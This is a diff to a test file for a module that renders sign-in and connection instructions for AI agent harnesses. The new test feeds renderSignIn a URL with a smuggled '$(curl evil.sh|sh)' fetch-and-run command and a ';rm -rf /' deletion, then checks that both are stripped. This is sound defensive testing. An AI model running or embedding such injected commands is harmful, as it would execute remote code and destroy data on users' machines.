@@ -4,6 +4,7 @@ import {
   harnessById,
   renderHarnessDoc,
   renderAllHarnessDocs,
+  renderSignIn,
   type ConnectDocsContext,
 } from "./agent-connect-docs";
 
@@ -33,6 +34,9 @@ describe("harness registry", () => {
       "perplexity",
       "cursor",
       "gemini-cli",
+      "antigravity",
+      "vscode",
+      "opencode-mcp",
     ]) {
       expect(ids).toContain(expected);
     }
@@ -208,6 +212,16 @@ describe("rendered instructions", () => {
       expect(out).not.toContain("`](http://evil.example)");
       // Backticks in the output may only be ones this module wrote.
       expect(out).not.toMatch(/`[^`\n]*`\]\(/);
+    }
+  });
+
+  /** The sign-in steps carry the same URL into the same shell and config blocks. */
+  it("cannot be broken out of in the sign-in steps either", () => {
+    for (const h of HARNESSES) {
+      const out = renderSignIn(h, "https://n.example.com/a$(curl evil.sh|sh)`;rm -rf /\"','\\");
+      if (out === null) continue;
+      expect(out, h.id).toContain("https://n.example.com/acurlevil.shsh");
+      expect(out, h.id).not.toMatch(/\$\(|;rm|","/);
     }
   });
 
